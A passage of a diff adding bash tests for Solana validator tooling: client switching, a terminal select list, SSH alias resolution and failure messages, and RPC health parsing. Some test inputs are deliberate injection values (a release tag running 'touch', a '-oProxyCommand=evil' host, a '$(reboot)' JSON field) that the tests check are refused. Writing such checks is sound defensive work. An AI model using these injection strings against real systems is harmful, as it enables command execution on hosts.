+  mv_rec "$WORK/mv-rec-jito.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no' "$S_JITO"
+  ARISE_AGAVE="FAKE arise.sh --host 1.2.3.4 --ssh-key $WORK/key --vote-account VoTe111 --network mainnet --commission-bps 500 --poh-pinned-core 4 --client agave --restart --identity $WORK/id.json"
+
+  out="$(STUB_RESPONSES=$WORK/mv-rec-jito.responses system "${st[@]}" --print)"
+  it "with its flags recorded, a Jito host is offered plain Agave"
+  assert_contains "$out" "agave       Move from Jito to plain Agave: arise.sh builds it on the host, rewrites validator.sh and restarts at a safe window"
+  it "the command drops the old client, its version and repo, and anything of Hexis's"
+  assert_contains "$out" "runs: ./arise.sh --host 1.2.3.4 --ssh-key $WORK/key --vote-account VoTe111 --network mainnet --commission-bps 500 --poh-pinned-core 4 --client agave --restart --identity <staked_identity.json>"
+  it "and a newer Jito, keeping the repo it is built from"
+  assert_contains "$out" "upgrade     Upgrade Jito: arise.sh builds the release you pick on the host and restarts onto it at a safe window"
+  assert_contains "$out" "--client-repo https://github.com/jito-foundation/jito-solana.git --commission-bps 500 --poh-pinned-core 4 --client jito --restart --identity <staked_identity.json>"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-rec-jito.responses" agave "${st[@]}" <<<"$WORK/id.json
+y")"
+  it "the agave goal asks for your identity file"
+  assert_contains "$out" "arise.sh checks the identity on the host against yours before it changes anything."
+  it "says what arise.sh is about to do, and asks before it does"
+  assert_order "$out" "It restarts the validator when a window with no leader slot comes, without asking again." "Running: ./arise.sh"
+  it "and on yes runs arise.sh with the recorded flags and the new client"
+  assert_contains "$out" "$ARISE_AGAVE"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-rec-jito.responses" agave "${st[@]}" <<<"$WORK/id.json
+n")"
+  it "anything but yes runs nothing"
+  assert_contains "$out" "Nothing was changed."
+  assert_not_contains "$out" "FAKE"
+  out="$(fsys "$WORK/mv-rec-jito.responses" agave "${st[@]}"; echo "rc=$?")"
+  it "with nobody to ask, the identity has to come after '--'"
+  assert_contains "$out" "'agave' needs your staked_identity.json: pass it after '--':  -- --identity <path>"
+  assert_not_contains "$out" "FAKE"
+  assert_contains "$(fsys "$WORK/mv-rec-jito.responses" agave "${st[@]}" -- --identity "$WORK/id.json")" "$ARISE_AGAVE"
+  it "--tag names the release to build"
+  assert_contains "$(fsys "$WORK/mv-rec-jito.responses" upgrade "${st[@]}" --tag v4.4.2-jito -- --identity "$WORK/id.json")" \
+    "--client jito --client-version v4.4.2-jito --restart --identity $WORK/id.json"
+  out="$(fsys "$WORK/mv-rec-jito.responses" agave "${st[@]}" -- --identity "$WORK/id.json")"
+  it "arise.sh keeps no copy of the validator.sh it replaces, so one is made first"
+  assert_contains "$out" "The validator.sh there now is kept as /home/sol/validator.sh.before-arise."
+  grep -v 'cp -p' "$WORK/mv-rec-jito.responses" > "$WORK/mv-rec-nocopy.responses"
+  out="$(fsys "$WORK/mv-rec-nocopy.responses" agave "${st[@]}" -- --identity "$WORK/id.json"; echo "rc=$?")"
+  it "and arise.sh is not run when the copy could not be made"
+  assert_contains "$out" "not running arise.sh without one"
+  assert_not_contains "$out" "FAKE"
+  assert_contains "$out" "rc=1"
+
+  # Nothing recorded: the flags are read back from the validator.sh on the host
+  S_FULL="${S_MAIN}    --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 ${SL}    --commission-bps 800 ${SL}    --xdp-cpu-cores 2 ${SL}    --poh-pinned-cpu-core 12 ${SL}    --xdp-interface enp1s0 ${SL}    --xdp-zero-copy ${SL}"
+  st_host "$WORK/mv-guess-fd.responses" "$FD_CC" "${S_JITO}${S_FULL}"
+  printf '%s\n' '*cp -p /home/sol/validator.sh*|copied' >> "$WORK/mv-guess-fd.responses"
+  GUESSED="--vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 --network mainnet --commission-bps 800 --xdp-cpu-cores 2 --poh-pinned-core 12 --xdp-interface enp1s0 --xdp-zero-copy on --no-auto-disks --no-perch --client agave --restart"
+  out="$(STUB_RESPONSES=$WORK/mv-guess-fd.responses system "${st[@]}" --print)"
+  it "from Hexis Firedancer with Jito behind it, plain Agave is offered even where arise.sh recorded nothing"
+  assert_contains "$out" "agave       Move from Firedancer to plain Agave: arise.sh installs it beside Firedancer, then Firedancer is stopped and it is started"
+  it "with its flags read back from validator.sh: vote account, cluster, commission and XDP, disks and perch left alone"
+  assert_contains "$out" "runs: ./arise.sh --host 1.2.3.4 --ssh-key $WORK/key ${GUESSED} --identity <staked_identity.json>"
+  it "and says that they were worked out, not recorded"
+  assert_contains "$out" "these were worked out from validator.sh there. Check them before you run it"
+  it "so from Hexis Firedancer all three Agave-family clients can be chosen"
+  assert_contains "$out" "jito        Go back from Firedancer to Jito"
+  assert_contains "$out" "hexis       Move from Firedancer to the Hexis Agave client"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-guess-fd.responses" agave "${st[@]}" <<<"$WORK/id.json
+y")"
+  it "run at a terminal, it says what arise.sh changes besides the client before it asks"
+  assert_order "$out" "it applies its own users, SSH hardening and firewall rules" "FAKE arise.sh --host 1.2.3.4 --ssh-key $WORK/key ${GUESSED} --identity $WORK/id.json"
+  out="$(fsys "$WORK/mv-guess-fd.responses" agave "${st[@]}" -- --identity "$WORK/id.json"; echo "rc=$?")"
+  it "with nobody there to check them, flags that were worked out are not run"
+  assert_contains "$out" "only run with you there to check them"
+  assert_not_contains "$out" "FAKE"
+  assert_contains "$out" "rc=1"
+  st_host "$WORK/mv-guess-noxdp.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no' "${S_JITO}${S_MAIN}    --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 ${SL}"
+  it "a validator.sh with no XDP flags is kept without XDP"
+  assert_contains "$(STUB_RESPONSES=$WORK/mv-guess-noxdp.responses system agave "${st[@]}" --print)" "--network mainnet --no-xdp --no-auto-disks --no-perch --client agave"
+  sed 's|--ledger /mnt/ledger|--ledger /data/ledger|' "$WORK/mv-guess-noxdp.responses" > "$WORK/mv-guess-ledger.responses"
+  it "a ledger where arise.sh would not put it is not handed to arise.sh"
+  out="$(STUB_RESPONSES=$WORK/mv-guess-ledger.responses system agave "${st[@]}" || true)"
+  assert_contains "$out" "they could not be worked out"
+  assert_not_contains "$out" "Running:"
+
+  it "the jito goal has nothing to do on a Jito host"
+  assert_contains "$(STUB_RESPONSES=$WORK/mv-rec-jito.responses system jito "${st[@]}")" "Nothing to do for 'jito': sol@1.2.3.4 already runs Jito"
+
+  mv_rec "$WORK/mv-rec-hexis.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no\nagave_release=v4.0.0+concorde.1' "$S_HEXIS"
+  it "leaving the Hexis Agave client for Jito is the jito goal"
+  assert_contains "$(STUB_RESPONSES=$WORK/mv-rec-hexis.responses system "${st[@]}" --print)" \
+    "jito        Move from Hexis Agave to Jito: arise.sh builds it on the host, rewrites validator.sh and restarts at a safe window"
+
+  mv_rec "$WORK/mv-rec-fd.responses" "$FD_CC" "$S_JITO"
+  out="$(STUB_RESPONSES=$WORK/mv-rec-fd.responses system "${st[@]}" --print)"
+  it "from Firedancer with Jito behind it, plain Agave is installed beside Firedancer and switched to"
+  assert_contains "$out" "agave       Move from Firedancer to plain Agave: arise.sh installs it beside Firedancer, then Firedancer is stopped and it is started"
+  it "while Jito, which is already there, is only the way back"
+  assert_contains "$out" "jito        Go back from Firedancer to Jito"
+
+  it "a validator user that is not sol is not handed to arise.sh, which knows no other"
+  sed 's|/home/sol|/home/validator|g' "$WORK/mv-rec-jito.responses" > "$WORK/mv-rec-user.responses"
+  out="$(STUB_RESPONSES=$WORK/mv-rec-user.responses system agave "${st[@]}" --user validator || true)"
+  assert_contains "$out" "'agave' does not apply to validator@1.2.3.4: arise.sh does this, and it only knows the validator user 'sol'"
+
+  it "arise_flags_for leaves the flags of a client that is staying alone, apart from its version"
+  assert_eq "$(arise_flags_for "--network mainnet --client agave --client-version v4.4.1 --client-repo https://example.com/a.git --no-xdp" agave v4.4.2)" \
+    "--network mainnet --client-repo https://example.com/a.git --no-xdp --client agave --client-version v4.4.2"
+  it "and drops Firedancer's when the host leaves it"
+  assert_eq "$(arise_flags_for "--client firedancer --fd-tag v26.2.0+concorde.1 --fd-vanilla --network mainnet --build-client" jito)" "--network mainnet --client jito"
 
   it "a release whose tag carries shell syntax is not put into a command"
   out="$(STUB_RELEASES="v9';touch $WORK/pwned;'|agave-validator-linux-amd64" STUB_RESPONSES=$WORK/st-hexis.responses system upgrade "${st[@]}" -- --dry-run; echo "rc=$?")"
@@ -2837,6 +3499,629 @@ group "client switch (arise.sh on a live host)"
 
   it "a dry run says what --restart would do"
   assert_contains "$(arise "${sw_base[@]}" --dry-run --restart)" "[DRY RUN] --restart: if a validator is running, would wait for a restart window"
+fi
+
+if should_run "select"; then
+group "the select list"
+  # A list drawn at a terminal cannot be driven through a pipe, so these run on
+  # a pseudo-terminal with the keys typed at it (test/pty-run.py).
+  cat > "$WORK/sel.sh" <<'SEL'
+source "$1/lib/hexis.sh"
+ui_select "Pick one" "alpha  first" "beta   second" "gamma  third"
+echo "CHOICE=$UI_CHOICE"
+SEL
+  sel() { python3 "$ROOT/test/pty-run.py" "$1" bash "$WORK/sel.sh" "$ROOT" | tr -d '\r' | grep -a -o 'CHOICE=-\{0,1\}[0-9]*'; }
+
+  it "Enter takes the line the list starts on"
+  assert_eq "$(sel '\r')" "CHOICE=0"
+  it "down moves to the next line"
+  assert_eq "$(sel '\e[B\r')" "CHOICE=1"
+  it "up from the first line goes round to the last"
+  assert_eq "$(sel '\e[A\r')" "CHOICE=2"
+  it "down from the last line goes round to the first"
+  assert_eq "$(sel '\e[B\e[B\e[B\r')" "CHOICE=0"
+  it "j and k move as the arrows do"
+  assert_eq "$(sel 'jjk\r')" "CHOICE=1"
+  it "a digit jumps to that line"
+  assert_eq "$(sel '3\r')" "CHOICE=2"
+  it "a digit past the end is ignored"
+  assert_eq "$(sel '9\r')" "CHOICE=0"
+  it "q leaves without choosing"
+  assert_eq "$(sel 'q')" "CHOICE=-1"
+  it "Esc leaves without choosing"
+  assert_eq "$(sel '\e')" "CHOICE=-1"
+  it "moving and then leaving still chooses nothing"
+  assert_eq "$(sel '\e[Bq')" "CHOICE=-1"
+  it "the cursor is put back when the list is done"
+  assert_contains "$(python3 "$ROOT/test/pty-run.py" '\r' bash "$WORK/sel.sh" "$ROOT")" $'\033[?25h'
+
+  # system.sh at a terminal, with the scripts behind the goals stood in for
+  sk="$WORK/select-checkout"; mkdir -p "$sk"
+  cp "$ROOT/system.sh" "$sk/"; cp -R "$ROOT/lib" "$sk/"
+  for s in reawaken.sh ascend.sh; do
+    printf '#!/usr/bin/env bash\necho "FAKE %s $*"\nexit 0\n' "$s" > "$sk/$s"; chmod +x "$sk/$s"
+  done
+  printf '%s\n' '*echo ok*|ok' '*system-facts*|agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.1.0+concorde.1\nfd_config=yes\nfd_arb=yes' \
+    '*cat /home/sol/validator.sh*|#!/bin/bash\nexec agave-validator \\\\\\\\\n    --identity /home/sol/identity.json \\\\\\\\\n    --block-engine-url https://ny.mainnet.block-engine.jito.wtf \\\\\\\\\n    --expected-genesis-hash 5eykt4UsFv8P8NJdTREpY1vzqKqZKvdpKuc147dw2N9d \\\\\\\\\n    --ledger /mnt/ledger' > "$WORK/select-host.responses"
+  ssys() { ( cd "$sk" && STUB_RELEASES='v26.2.0+concorde.1|firedancer-linux-amd64' STUB_RESPONSES="$WORK/select-host.responses" \
+             python3 "$ROOT/test/pty-run.py" "$1" ./system.sh --host 1.2.3.4 --ssh-key "$WORK/key" ) | tr -d '\r'; }
+
+  out="$(ssys '\r')"
+  it "at a terminal system.sh offers the moves as a list, not a number to type"
+  assert_contains "$out" "up/down to move, Enter to choose, q to leave"
+  assert_not_contains "$out" "Choice [q]:"
+  it "Enter on the first line runs that move"
+  assert_contains "$out" "FAKE reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag v26.2.0+concorde.1"
+  : > "$sk/fd"
+  out="$(ssys '\e[B\rfd\r')"
+  it "the second is the move to vanilla Firedancer, which asks for the binary you built"
+  assert_contains "$out" "Path to the vanilla Firedancer binary you built"
+  it "and hands it on with the move"
+  assert_contains "$out" "FAKE reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary fd"
+  out="$(ssys '\e[B\r\r')"
+  it "Enter at that question leaves the host as it is"
+  assert_contains "$out" "Nothing was changed."
+  assert_not_contains "$out" "FAKE"
+  it "the third goes back to the client behind Firedancer, under that client's name"
+  assert_contains "$(ssys '\e[B\e[B\r')" "FAKE reawaken.sh rollback --host 1.2.3.4"
+  out="$(ssys '\e[B\e[B\e[B\r')"
+  it "the last line leaves the host as it is"
+  assert_contains "$out" "Nothing was changed."
+  assert_not_contains "$out" "FAKE"
+  out="$(ssys 'q')"
+  it "q leaves the host as it is"
+  assert_contains "$out" "Nothing was changed."
+  assert_not_contains "$out" "FAKE"
+fi
+
+if should_run "alias"; then
+group "SSH config aliases and why a connection failed"
+  # shellcheck source=../lib/hexis.sh
+  source "${ROOT}/lib/hexis.sh"
+  # shellcheck source=../lib/remote.sh
+  source "${ROOT}/lib/remote.sh"
+
+  mkdir -p "$WORK/home/.ssh"
+  cp "$WORK/key" "$WORK/home/.ssh/alias_key"
+  {
+    echo "chimp_main|5.6.7.8|~/.ssh/alias_key|22|"
+    echo "nokey|5.6.7.9||22|"
+    echo "jumped|5.6.7.10|$WORK/key|22|bastion"
+    echo "oddport|5.6.7.11|$WORK/key|2222|"
+    echo "missingkey|5.6.7.12|~/.ssh/not-there|22|"
+  } > "$WORK/sshconfig"
+  al() { ( export HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig"; SSH_HOST="$1"; SSH_KEY="${2-}"
+           resolve_host_alias >/dev/null; echo "$SSH_HOST|$SSH_KEY|$HOST_ALIAS|$KEY_FROM_CONFIG" ); }
+
+  it "an alias becomes its address, with the key its config names"
+  assert_eq "$(al chimp_main)" "5.6.7.8|$WORK/home/.ssh/alias_key|chimp_main|true"
+  it "a key given on the command line wins over the config's"
+  assert_eq "$(al chimp_main /my/key)" "5.6.7.8|/my/key|chimp_main|false"
+  it "an alias with no key of its own leaves the key to be asked for"
+  assert_eq "$(al nokey)" "5.6.7.9||nokey|false"
+  it "a key the config names but that does not exist is not used"
+  assert_eq "$(al missingkey)" "5.6.7.12||missingkey|false"
+  it "an alias with a proxy is connected to through the alias, so ssh keeps the proxy"
+  assert_eq "$(al jumped)" "jumped|$WORK/key|jumped|true"
+  it "and so is one with its own port"
+  assert_eq "$(al oddport)" "oddport|$WORK/key|oddport|true"
+  it "an IP address is left alone"
+  assert_eq "$(al 1.2.3.4 /k)" "1.2.3.4|/k||false"
+  it "a name the config does not know is left alone"
+  assert_eq "$(al validator.example.com /k)" "validator.example.com|/k||false"
+  it "something that is not a name is never looked up"
+  assert_eq "$(al '-oProxyCommand=evil' /k)" "-oProxyCommand=evil|/k||false"
+  it "a user@ in front of an alias is dropped before it is looked up"
+  assert_eq "$(al sol@chimp_main)" "5.6.7.8|$WORK/home/.ssh/alias_key|chimp_main|true"
+
+  al_host() {
+    printf '%s\n' '*echo ok*|ok' '*system-facts*|agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no' \
+      '*cat /home/sol/validator.sh*|#!/bin/bash\nexec agave-validator \\\\\\\\\n    --identity /home/sol/identity.json \\\\\\\\\n    --block-engine-url https://ny.mainnet.block-engine.jito.wtf \\\\\\\\\n    --expected-genesis-hash 5eykt4UsFv8P8NJdTREpY1vzqKqZKvdpKuc147dw2N9d \\\\\\\\\n    --ledger /mnt/ledger'
+  }
+  al_host > "$WORK/alias-host.responses"
+  export STUB_RELEASES='v26.2.0+concorde.1|firedancer-linux-amd64\nv5.0.0+concorde.1|agave-validator-linux-amd64,checksums.txt'
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_RESPONSES="$WORK/alias-host.responses" \
+        STUB_LOG="$WORK/alias.log" system --host chimp_main)
+  it "system.sh takes the address and key from the alias, with no --ssh-key"
+  assert_contains "$out" "Host:            sol@5.6.7.8"
+  it "it connects to the address with the config's key"
+  assert_contains "$(cat "$WORK/alias.log")" "-i $WORK/home/.ssh/alias_key sol@5.6.7.8"
+  it "each move is offered as this script with the goal, by alias"
+  assert_contains "$out" "./system.sh firedancer --host chimp_main"
+  it "and carries no key path"
+  assert_not_contains "$(grep -F 'system.sh firedancer' <<<"$out")" "--ssh-key"
+  it "the command that goal hands over to uses the alias too"
+  assert_contains "$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_RESPONSES="$WORK/alias-host.responses" \
+    system firedancer --host chimp_main --print)" "Would run: ./reawaken.sh stage --host chimp_main --fd-tag"
+
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_RESPONSES="$WORK/alias-host.responses" \
+        system --host chimp_main --ssh-key "$WORK/key")
+  it "a key given beside the alias is carried in the printed commands"
+  assert_contains "$out" "--host chimp_main --ssh-key $WORK/key"
+
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" system --host nokey)
+  it "an alias with no key says how to give one"
+  assert_contains "$out" "--ssh-key is required (or --host <an alias in your SSH config that has an IdentityFile>)"
+
+  for script in ascend reawaken; do
+    mode=upgrade; extra=(--hexis-binary "$WORK/binary")
+    if [[ "$script" == reawaken ]]; then mode=status; extra=(); fi
+    it "$script.sh takes an alias too"
+    out=$( (cd "$ROOT" && HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" STUB_EXIT=1 \
+      ./"$script".sh "$mode" --host chimp_main ${extra[@]+"${extra[@]}"}) 2>&1 )
+    assert_contains "$out" "Host: sol@5.6.7.8"
+  done
+  it "arise.sh takes an alias too"
+  out=$(HOME="$WORK/home" STUB_SSH_CONFIG="$WORK/sshconfig" arise --host chimp_main --identity "$WORK/id.json" \
+    --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 --network testnet --client-version v4.4.1-jito --dry-run)
+  assert_contains "$out" "sol@5.6.7.8"
+  it "arise.sh does not record how the host was reached"
+  assert_not_contains "$(sed -n '/\.arise-flags (mode 600)/,/^$/p' <<<"$out")" "chimp_main"
+
+  # Why a connection failed
+  SSH_KEY="$WORK/key"
+  ex() { ssh_explain_failure "$1" "sol@1.2.3.4"; }
+  it "a timeout is told apart"
+  assert_contains "$(ex 'ssh: connect to host 1.2.3.4 port 22: Operation timed out')" "no answer from 1.2.3.4 within 10 seconds"
+  it "Linux's wording of a timeout is the same case"
+  assert_contains "$(ex 'ssh: connect to host 1.2.3.4 port 22: Connection timed out')" "no answer from 1.2.3.4"
+  it "a refused connection is told apart"
+  assert_contains "$(ex 'ssh: connect to host 1.2.3.4 port 22: Connection refused')" "nothing accepts SSH on port 22"
+  it "a refused key names the user and what to check"
+  assert_contains "$(ex 'sol@1.2.3.4: Permission denied (publickey).')" "refused this key for 'sol': that user does not exist there, or the key is not in its authorized_keys"
+  it "a key with no passphrase is not blamed on the agent"
+  assert_not_contains "$(ex 'sol@1.2.3.4: Permission denied (publickey).')" "passphrase"
+  ssh-keygen -q -t ed25519 -N 'a passphrase' -f "$WORK/lockedkey" <<<y >/dev/null 2>&1
+  it "a key with a passphrase that no agent holds is pointed out"
+  assert_contains "$(SSH_KEY="$WORK/lockedkey" SSH_AUTH_SOCK="$WORK/no-agent" ex 'sol@1.2.3.4: Permission denied (publickey).')" \
+    "has a passphrase and is not loaded in your ssh-agent"
+  it "a changed host key says not to connect unless the server was reinstalled"
+  out=$(ex '@@@ WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED! @@@
+Host key verification failed.')
+  assert_contains "$out" "ssh-keygen -R 1.2.3.4"
+  assert_contains "$out" "do not connect"
+  it "a name that does not resolve is told apart"
+  assert_contains "$(ex 'ssh: Could not resolve hostname nope: nodename nor servname provided')" "does not resolve"
+  it "a connection closed before login suggests a ban"
+  assert_contains "$(ex 'kex_exchange_identification: Connection closed by remote host')" "fail2ban may have banned this address"
+  it "an error it does not know is quoted, without control characters"
+  assert_eq "$(ex "$(printf 'first line\nsomething \033[31mnew\033[0m happened')")" "ssh said: something [31mnew[0m happened"
+  it "no error text at all is said plainly"
+  assert_eq "$(ex '')" "ssh gave no reason"
+
+  out=$(STUB_SSH_FAIL='ssh: connect to host 1.2.3.4 port 22: Connection refused' system --host 1.2.3.4 --ssh-key "$WORK/key")
+  it "system.sh says why a host cannot be reached"
+  assert_contains "$out" "Why: 1.2.3.4 answers, but nothing accepts SSH on port 22"
+  it "and still points a new server at arise.sh"
+  assert_contains "$out" "./arise.sh --host 1.2.3.4"
+
+  for script in ascend reawaken; do
+    mode=upgrade; extra=(--hexis-binary "$WORK/binary")
+    if [[ "$script" == reawaken ]]; then mode=status; extra=(); fi
+    it "$script.sh says why a host cannot be reached"
+    out=$( (cd "$ROOT" && STUB_SSH_FAIL='sol@1.2.3.4: Permission denied (publickey).' \
+      ./"$script".sh "$mode" --host 1.2.3.4 --ssh-key "$WORK/key" ${extra[@]+"${extra[@]}"}) 2>&1 )
+    assert_contains "$out" "Why: 1.2.3.4 refused this key for 'sol'"
+  done
+
+  it "arise.sh says why the admin login failed"
+  out=$(STUB_SSH_FAIL='ssh: connect to host 1.2.3.4 port 22: Operation timed out' arise --host 1.2.3.4 --ssh-key "$WORK/key" \
+    --identity "$WORK/id.json" --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 --network testnet --client-version v4.4.1-jito)
+  assert_contains "$out" "Why: no answer from 1.2.3.4 within 10 seconds"
+  it "arise.sh says why the --root-user login failed"
+  out=$(STUB_SSH_FAIL='root@1.2.3.4: Permission denied (publickey).' arise --host 1.2.3.4 --ssh-key "$WORK/key" --root-user root \
+    --identity "$WORK/id.json" --vote-account 7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2 --network testnet --client-version v4.4.1-jito)
+  assert_contains "$out" "Why: 1.2.3.4 refused this key for 'root'"
+fi
+
+if should_run "health"; then
+group "validator health in system.sh"
+  # shellcheck source=../lib/hexis.sh
+  source "${ROOT}/lib/hexis.sh"
+  # shellcheck source=../lib/firedancer.sh
+  source "${ROOT}/lib/firedancer.sh"
+
+  # Run the generated host lines here. curl is a stub that answers each RPC
+  # method with the file of that name, and nothing when there is none.
+  hc="$(mktemp -d)"; mkdir "$hc/bin" "$hc/rpc"
+  cat > "$hc/bin/curl" <<'STUB'
+#!/usr/bin/env bash
+while [[ $# -gt 0 ]]; do [[ "$1" == "-d" ]] && body="$2"; shift; done
+method=$(sed -n 's/.*"method":"\([A-Za-z]*\)".*/\1/p' <<<"$body")
+printf '%s\n' "$body" >> "$HC_RPC/requests"
+[[ -f "$HC_RPC/$method" ]] && cat "$HC_RPC/$method"
+exit 0
+STUB
+  chmod +x "$hc/bin/curl"
+  HC_ID="DenT1ty111111111111111111111111111111111111"
+  HC_VOTE="7Np41oeYqPefeNQEHSv1UDhYrehxin3NStELsSKCT4K2"
+  hc_run() { ( export HC_RPC="$hc/rpc"; PATH="$hc/bin:$PATH"; eval "$(host_health_cmd 8899 "${1-$HC_ID}" "${2-$HC_VOTE}")" ) 2>&1; }
+  hc_set() { printf '%s\n' "$2" > "$hc/rpc/$1"; }
+  hc_healthy() {
+    rm -f "$hc/rpc/"*
+    hc_set getHealth '{"jsonrpc":"2.0","result":"ok","id":1}'
+    hc_set getEpochInfo '{"jsonrpc":"2.0","result":{"absoluteSlot":300001000,"epoch":700,"slotIndex":1000,"slotsInEpoch":432000},"id":1}'
+    hc_set getLeaderSchedule "{\"jsonrpc\":\"2.0\",\"result\":{\"$HC_ID\":[100,101,102,103,2500,2501,2502,2503]},\"id\":1}"
+    hc_set getVoteAccounts "{\"jsonrpc\":\"2.0\",\"result\":{\"current\":[{\"votePubkey\":\"$HC_VOTE\",\"nodePubkey\":\"$HC_ID\",\"activatedStake\":123456789000000,\"lastVote\":300000998}],\"delinquent\":[]},\"id\":1}"
+  }
+
+  hc_healthy
+  out=$(hc_run)
+  it "a healthy node is caught up"
+  assert_contains "$out" "behind=0"
+  it "the next leader slot is counted from where the epoch is now"
+  assert_contains "$out" "leader_in=1500"
+  it "leader slots already past are not counted as left"
+  assert_eq "$(grep -E '^leader_(total|left)=' <<<"$out" | paste -sd' ' -)" "leader_total=8 leader_left=4"
+  it "the vote account is voting, with its lag and stake"
+  assert_eq "$(grep -E '^(vote|vote_lag|stake_sol|vote_here)=' <<<"$out" | paste -sd' ' -)" "vote=current vote_lag=2 stake_sol=123456 vote_here=yes"
+  it "the epoch and how far through it is are given"
+  assert_eq "$(grep -E '^epoch' <<<"$out" | paste -sd' ' -)" "epoch=700 epoch_pct=0"
+  it "the leader schedule is asked for this identity only"
+  assert_contains "$(cat "$hc/rpc/requests")" "\"method\":\"getLeaderSchedule\",\"params\":[null,{\"identity\":\"$HC_ID\"}]"
+  it "and the vote accounts for this vote account only"
+  assert_contains "$(cat "$hc/rpc/requests")" "\"votePubkey\":\"$HC_VOTE\""
+
+  hc_set getHealth '{"jsonrpc":"2.0","error":{"code":-32005,"message":"Node is behind by 42 slots","data":{"numSlotsBehind":42}},"id":1}'
+  it "a node that is behind says by how many slots"
+  assert_contains "$(hc_run)" "behind=42"
+
+  hc_set getHealth '{"jsonrpc":"2.0","error":{"code":-32005,"message":"Node is unhealthy","data":{}},"id":1}'
+  it "a node that is unhealthy without a number says so"
+  assert_contains "$(hc_run)" "behind=unknown"
+
+  hc_healthy
+  hc_set getVoteAccounts "{\"jsonrpc\":\"2.0\",\"result\":{\"current\":[],\"delinquent\":[{\"votePubkey\":\"$HC_VOTE\",\"nodePubkey\":\"0therNode1111111111111111111111111111111111\",\"activatedStake\":5000000000,\"lastVote\":299990000}]},\"id\":1}"
+  out=$(hc_run)
+  it "a delinquent vote account is reported as that"
+  assert_contains "$out" "vote=delinquent"
+  it "a vote account that votes through another identity is told apart"
+  assert_contains "$out" "vote_here=no"
+
+  hc_set getVoteAccounts '{"jsonrpc":"2.0","result":{"current":[],"delinquent":[]},"id":1}'
+  it "a vote account the node does not know is absent"
+  assert_contains "$(hc_run)" "vote=absent"
+
+  hc_set getLeaderSchedule '{"jsonrpc":"2.0","result":{},"id":1}'
+  out=$(hc_run)
+  it "an identity with no leader slots has none"
+  assert_contains "$out" "leader_total=0"
+  it "and no next one"
+  assert_not_contains "$out" "leader_in="
+
+  hc_healthy
+  out=$(hc_run "" "")
+  it "with no identity or vote account, sync is still read"
+  assert_contains "$out" "behind=0"
+  it "and nothing is said about leader slots or votes"
+  assert_not_contains "$out" "leader_total"
+  assert_not_contains "$out" "vote="
+
+  rm -f "$hc/rpc/"*
+  it "an RPC that does not answer is down, and nothing else is said"
+  assert_eq "$(hc_run)" "rpc=down"
+
+  hc_set getHealth '<html>502 Bad Gateway</html>'
+  it "an answer that is not JSON counts as down"
+  assert_eq "$(hc_run)" "rpc=down"
+
+  hc_healthy
+  hc_set getEpochInfo '{"result":{"slotIndex":"$(reboot)","slotsInEpoch":[],"epoch":"x"}}'
+  hc_set getVoteAccounts '{"result":{"current":["junk",{"lastVote":"x","activatedStake":null,"nodePubkey":7}]}}'
+  out=$(hc_run)
+  it "answers of the wrong shape are left out, not printed"
+  assert_not_contains "$out" "reboot"
+  it "and do not stop what could be read"
+  assert_contains "$out" "behind=0"
+
+  # system.sh, with the host's answers stubbed
+  hl_host() {   # <health answer> <extra facts>
+    printf '%s\n' '*echo ok*|ok' \
+      "*system-facts*|agave_active=active\\nfd_enabled=disabled\\nfd_release=\\nfd_config=no$2" \
+      "*key-info*|/home/sol/identity.json|/home/sol/staked_identity.json|$HC_ID" \
+      "*host-health*|$1" \
+      "*cat /home/sol/validator.sh*|#!/bin/bash\\nexec agave-validator \\\\\\\\\\n    --identity /home/sol/identity.json \\\\\\\\\\n    --vote-account $HC_VOTE \\\\\\\\\\n    --rpc-port 8899 \\\\\\\\\\n    --accounts /mnt/accounts \\\\\\\\\\n    --block-engine-url https://ny.mainnet.block-engine.jito.wtf \\\\\\\\\\n    --ledger /mnt/ledger"
+  }
+  hl=(--host 1.2.3.4 --ssh-key "$WORK/key")
+  hl_host 'rpc=up\nbehind=0\nepoch=700\nepoch_pct=61\nleader_total=1200\nleader_left=340\nleader_in=1800\nvote=current\nvote_lag=2\nstake_sol=123456\nvote_here=yes' \
+    '\nagave_since=273600\ndisk_ledger=61% 1.2T\ndisk_accounts=40% 800G\ndisk_root=20% 150G\nclock_synced=yes\nreboot_required=yes\nperch_active=active' > "$WORK/hl-ok.responses"
+  out=$(STUB_RESPONSES="$WORK/hl-ok.responses" STUB_LOG="$WORK/hl-ok.log" system "${hl[@]}")
+
+  it "system.sh shows which key the identity link points at, and its pubkey"
+  assert_contains "$out" "Identity:        /home/sol/identity.json -> /home/sol/staked_identity.json  $HC_ID"
+  it "and that this is the node the vote account votes through"
+  assert_contains "$out" "this is the voting node"
+  it "system.sh says the node is caught up and for how long it has run"
+  assert_contains "$out" "Sync:            caught up, running for 3d 4h"
+  it "system.sh shows the vote account's state, lag and stake"
+  assert_contains "$out" "Vote account:    voting ($HC_VOTE), last vote 2 slots back, 123456 SOL active stake"
+  it "system.sh turns slots until the next leader slot into time"
